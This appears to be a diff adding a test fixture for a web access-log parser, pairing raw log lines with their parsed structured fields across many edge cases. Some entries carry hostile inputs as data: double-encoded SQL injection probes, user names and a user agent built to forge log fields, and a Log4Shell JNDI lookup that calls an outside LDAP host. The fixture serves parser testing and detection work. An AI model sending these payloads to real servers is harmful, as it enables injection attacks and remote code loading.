@@ -1,0 +1,418 @@
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 417 "-" "curl/8.23.0"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+  attributes[user_agent.original] = "curl/8.23.0"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /missing?q=%2527%2520UNION%252f**%252fSELECT HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/missing?q=' UNION SELECT"
+  attributes[url.path] = "/missing"
+  attributes[url.query] = "q=%2527%2520UNION%252f**%252fSELECT"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /index.html?id=1&name=a%20b HTTP/1.1" 200 436 "-" "curl/8.23.0"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "436"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/index.html?id=1&name=a b"
+  attributes[url.path] = "/index.html"
+  attributes[url.query] = "id=1&name=a%20b"
+  attributes[user_agent.original] = "curl/8.23.0"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 436 "https://example.com/start" "Mozilla/5.0 (X11; Linux x86_64)"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.request.referrer] = "https://example.com/start"
+  attributes[http.response.body.bytes] = "436"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+  attributes[user_agent.original] = "Mozilla/5.0 (X11; Linux x86_64)"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 637 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "637"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - alice [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  user.name = "alice"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - a\" 200 [1/Jan/2026 \\ b [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 637 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  user.name = "a\\\" 200 [1/Jan/2026 \\\\ b"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "637"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - alice [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 637 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  user.name = "alice"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "637"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /a b" 400 446 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "446"
+  attributes[http.response.status_code] = "400"
+  attributes[url.decoded] = "/a b"
+  attributes[url.path] = "/a b"
+
+203.0.113.9 - "" [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 637 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "637"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "\x16\x03\x01\x02" 400 446 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.response.body.bytes] = "446"
+  attributes[http.response.status_code] = "400"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 400 446 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "446"
+  attributes[http.response.status_code] = "400"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /old09" 404 236 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "236"
+  attributes[http.response.status_code] = "404"
+  attributes[url.decoded] = "/old09"
+  attributes[url.path] = "/old09"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "PRI * HTTP/2.0" 400 446 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "PRI"
+  attributes[http.response.body.bytes] = "446"
+  attributes[http.response.status_code] = "400"
+  attributes[http.version] = "2.0"
+  attributes[url.decoded] = "*"
+  attributes[url.path] = "*"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /a\"b\\c<d> HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/a\"b\\c<d>"
+  attributes[url.path] = "/a\\\"b\\\\c<d>"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET http://other.example/x HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "http://other.example/x"
+  attributes[url.path] = "http://other.example/x"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "OPTIONS * HTTP/1.1" 200 124 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "OPTIONS"
+  attributes[http.response.body.bytes] = "124"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "*"
+  attributes[url.path] = "*"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /\xc3\xa4?\xff=1 HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/ä?\xff=1"
+  attributes[url.path] = "/\\xc3\\xa4"
+  attributes[url.query] = "\\xff=1"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "POST /login HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "POST"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/login"
+  attributes[url.path] = "/login"
+
+203.0.113.9 - - [01/Jan/2027:11:36:53 +0000] "-" 408 0 "-" "-"
+  @timestamp = 2027-01-01T11:36:53Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.response.body.bytes] = "0"
+  attributes[http.response.status_code] = "408"
+
+shop.example:80 203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 417 "-" "curl/8.23.0"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.domain] = "shop.example"
+  attributes[url.path] = "/"
+  attributes[user_agent.original] = "curl/8.23.0"
+
+shop.example:80 203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /missing?q=%2527%2520UNION%252f**%252fSELECT HTTP/1.1" 404 414 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "414"
+  attributes[http.response.status_code] = "404"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/missing?q=' UNION SELECT"
+  attributes[url.domain] = "shop.example"
+  attributes[url.path] = "/missing"
+  attributes[url.query] = "q=%2527%2520UNION%252f**%252fSELECT"
+
+shop.example:80 203.0.113.9 - a\" 200 [1/Jan/2026 \\ b [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 637 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  user.name = "a\\\" 200 [1/Jan/2026 \\\\ b"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "637"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.domain] = "shop.example"
+  attributes[url.path] = "/secret/"
+
+shop.example:80 203.0.113.9 - - [01/Jan/2027:11:36:53 +0000] "-" 408 0 "-" "-"
+  @timestamp = 2027-01-01T11:36:53Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.response.body.bytes] = "0"
+  attributes[http.response.status_code] = "408"
+  attributes[url.domain] = "shop.example"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 191
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "191"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+
+203.0.113.9 - "" [01/Jan/2027:11:36:52 +0000] "GET /secret/ HTTP/1.1" 401 421
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "421"
+  attributes[http.response.status_code] = "401"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/secret/"
+  attributes[url.path] = "/secret/"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "OPTIONS * HTTP/1.1" 200 -
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.method] = "OPTIONS"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "*"
+  attributes[url.path] = "*"
+
+203.0.113.9 - - [01/Jan/2027:11:36:53 +0000] "-" 408 -
+  @timestamp = 2027-01-01T11:36:53Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "failure"
+  source.ip = 203.0.113.9
+  attributes[http.response.status_code] = "408"
+
+2001:db8::7 - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 417 "-" "evil\" 200 1 \"-\" \"x\t${jndi:ldap://203.0.113.5/a}"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 2001:db8::7
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+  attributes[user_agent.original] = "evil\\\" 200 1 \\\"-\\\" \\\"x\\t${jndi:ldap://203.0.113.5/a}"
+
+[2001:db8::1]:443 2001:db8::7 - a b [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 417 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  user.name = "a b"
+  source.ip = 2001:db8::7
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/"
+  attributes[url.domain] = "2001:db8::1"
+  attributes[url.path] = "/"
+
+client.example - - [01/Jan/2027:11:36:52 +0000] "GET / HTTP/1.1" 200 417 "-" "-"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[source.address] = "client.example"
+  attributes[url.decoded] = "/"
+  attributes[url.path] = "/"
+
+203.0.113.9 - - [01/Jan/2027:11:36:52 +0000] "GET /?q=1+UNION/**/SELECT+%2527 HTTP/1.1" 200 417 "-" "-" "198.51.100.1"
+  @timestamp = 2027-01-01T11:36:52Z
+  event.category = "web"
+  event.action = "http_request"
+  event.outcome = "success"
+  source.ip = 203.0.113.9
+  attributes[http.request.forwarded_for] = "198.51.100.1"
+  attributes[http.request.method] = "GET"
+  attributes[http.response.body.bytes] = "417"
+  attributes[http.response.status_code] = "200"
+  attributes[http.version] = "1.1"
+  attributes[url.decoded] = "/?q=1 UNION SELECT '"
+  attributes[url.path] = "/"
+  attributes[url.query] = "q=1+UNION/**/SELECT+%2527"
+
